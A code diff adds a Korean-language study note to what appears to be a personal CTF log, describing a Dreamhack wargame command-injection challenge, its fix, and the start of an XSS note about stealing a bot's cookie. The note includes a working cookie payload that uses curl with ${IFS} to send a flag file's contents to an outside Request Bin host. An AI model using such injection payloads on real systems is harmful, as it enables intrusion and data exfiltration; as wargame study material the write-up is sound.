@@ -466,6 +466,17 @@ const CTFS = [];
 
 // 공부 기록: category 는 web, pwn, rev, forensics, crypto, network, system 중 하나
 const NOTES = [
+  // ===== 2026.12.17 Dreamhack 워게임 =====
+  { category: "web", date: "2026.12", title: "백업 쿠키에 숨긴 명령어로 flag를 밖으로 보냈다", chall: "Simple Note Manager", cid: 1751,
+    summary: "백업 시각 쿠키가 셸 명령어에 그대로 들어가서, 공백 대신 ${IFS}를 쓴 curl 명령으로 flag를 Request Bin에 보냄",
+    sections: [
+      { h: "구조", p: "메모를 만들고 /backup_notes를 부르면 서버가 backup-timestamp 쿠키 값을 받아 cp ./tmp/notes.tmp /tmp/{쿠키값} 명령을 실행합니다. 응답은 메모 목록으로 돌아갈 뿐이라 명령어 결과는 화면에 보이지 않습니다. flag는 코드가 아니라 app 폴더 안의 flag 파일에 있고, Dockerfile을 보면 curl이 설치되어 있습니다." },
+      { h: "취약점", p: "subprocess.Popen(f'cp ... /tmp/{timestamp}', shell=True)는 쿠키 값을 글자 그대로 명령어에 끼워 넣고 셸이 해석하게 합니다. 쿠키는 내가 마음대로 정할 수 있으니 ; && | 같은 기호로 다른 명령을 이어 붙일 수 있습니다. 이것이 Command Injection입니다." },
+      { h: "풀이 과정", p: "1) 메모가 0개면 404로 끝나서 먼저 /create_note로 메모를 하나 만듭니다. 2) 결과가 안 보이는 문제라서 curl로 flag 내용을 내 Request Bin 주소에 실어 보냅니다. $(cat flag)를 쓰면 파일 내용이 그 자리에 들어갑니다. 3) 로컬 서버에 print를 넣어 보니 쿠키에 공백이 있으면 Flask가 값을 잘라 숫자만 도착했습니다. 그래서 공백 대신 ${IFS}를 쓰고 Cookie 헤더를 직접 적어 보냈습니다. 4) Request Bin에 c=DH{...}가 찍히면 성공입니다.",
+        code: "Cookie: backup-timestamp=123&&curl${IFS}-g${IFS}https://내주소.request.dreamhack.games/?c=$(cat${IFS}flag)" },
+      { h: "배운 개념", p: "결과가 안 보이는 명령 실행은 curl 같은 도구로 결과를 밖으로 보내서 확인합니다. 공격이 안 될 때는 추측보다 로컬에서 서버를 켜고 받은 값을 print로 찍어 보는 것이 가장 빠릅니다. 드림핵 서버가 자꾸 꺼진 것은 서버 쪽이 불안정했던 탓이었고, 처음 짠 코드도 실제 서버에서는 동작했습니다." },
+      { h: "막는 법", p: "셸을 거치지 않고 subprocess.run(['cp', src, dst])처럼 인자를 목록으로 넘깁니다. 파일 이름에 쓸 값은 사용자 쿠키가 아니라 서버가 직접 만든 시각을 쓰고, 꼭 받아야 한다면 숫자와 점만 허용합니다." }
+    ]},
   // ===== 2026.12.14 Dreamhack 워게임 =====
   { category: "web", date: "2026.12", title: "입력을 그대로 돌려준 /vuln이 봇의 쿠키를 메모장에 적게 했다", chall: "xss-1", cid: 28,
     summary: "/vuln이 param을 그대로 HTML로 돌려줘서, 봇 브라우저에서 스크립트를 돌려 flag 쿠키를 /memo에 남김",
